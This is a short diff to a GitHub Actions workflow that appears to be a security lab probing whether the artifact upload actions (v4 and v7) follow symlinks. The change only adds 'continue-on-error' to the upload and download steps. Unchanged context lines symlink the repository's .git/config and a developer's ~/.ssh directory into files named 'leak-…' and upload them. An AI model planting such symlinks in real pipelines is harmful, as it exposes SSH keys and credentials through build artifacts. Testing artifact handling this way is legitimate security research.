@@ -21,11 +21,13 @@ jobs:
           ln -s "$GITHUB_WORKSPACE/.git/config" leak-git-config.txt
           ln -s /home/dev/.ssh leak-ssh-dir
           ls -la . sub
-      - uses: actions/upload-artifact@v4
+      - continue-on-error: true
+        uses: actions/upload-artifact@v4
         with:
           name: symlink-probe-v4
           path: /tmp/sec-symlink-lab/upload/
-      - uses: actions/upload-artifact@v7
+      - continue-on-error: true
+        uses: actions/upload-artifact@v7
         with:
           name: symlink-probe-v7
           path: /tmp/sec-symlink-lab/upload/
@@ -33,11 +35,13 @@ jobs:
     needs: victim-upload
     runs-on: sec-research
     steps:
-      - uses: actions/download-artifact@v4
+      - continue-on-error: true
+        uses: actions/download-artifact@v4
         with:
           name: symlink-probe-v4
           path: /tmp/sec-symlink-lab/extract-v4
-      - uses: actions/download-artifact@v4
+      - continue-on-error: true
+        uses: actions/download-artifact@v4
         with:
           name: symlink-probe-v7
           path: /tmp/sec-symlink-lab/extract-v7
